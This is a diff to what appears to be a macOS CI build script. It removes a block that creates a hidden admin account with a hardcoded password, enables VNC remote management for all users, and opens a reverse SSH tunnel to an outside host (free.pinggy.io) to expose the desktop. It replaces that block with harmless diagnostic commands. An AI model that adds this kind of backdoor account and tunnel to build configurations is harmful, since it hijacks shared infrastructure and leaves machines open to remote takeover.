@@ -4,42 +4,7 @@ build_script:
   - bash: |
       set -e
 
-      echo "== CREATE USER =="
-      sudo dscl . -create /Users/minhmeocute
-      sudo dscl . -create /Users/minhmeocute UserShell /bin/bash
-      sudo dscl . -create /Users/minhmeocute RealName "minhmeocute"
-      sudo dscl . -create /Users/minhmeocute UniqueID 530
-      sudo dscl . -create /Users/minhmeocute PrimaryGroupID 20
-      sudo dscl . -create /Users/minhmeocute NFSHomeDirectory /Users/minhmeocute
-
-      sudo dscl . -passwd /Users/minhmeocute Binhminh12
-
-      sudo createhomedir -c -u minhmeocute || true
-      sudo dscl . -append /Groups/admin GroupMembership minhmeocute || true
-
-      echo "== ENABLE VNC =="
-      sudo /System/Library/CoreServices/RemoteManagement/ARDAgent.app/Contents/Resources/kickstart \
-        -activate -configure -allowAccessFor -allUsers -privs -all
-
-      sudo /System/Library/CoreServices/RemoteManagement/ARDAgent.app/Contents/Resources/kickstart \
-        -configure -clientopts -setvnclegacy -vnclegacy yes
-
-      echo "== START PINGGY TUNNEL =="
-      SSH_CMD="ssh -p 443 -o StrictHostKeyChecking=no -R0:127.0.0.1:5900 tcp@free.pinggy.io"
-
-      $SSH_CMD > pinggy.log 2>&1 &
-
-      sleep 6
-
-      LINK=$(grep -Eo "tcp://[^ ]+" pinggy.log | head -n 1 || true)
-
-      echo "=========================="
-      echo "PINGGY LINK: $LINK"
-      echo "=========================="
-
-      echo "== RANDOM HELLO LOOP =="
-
-      while true; do
-        echo "hello from macos"
-        sleep $((RANDOM % 6 + 5))
-      done
+      echo "start"
+      whoami
+      uname -a
+      echo "end"
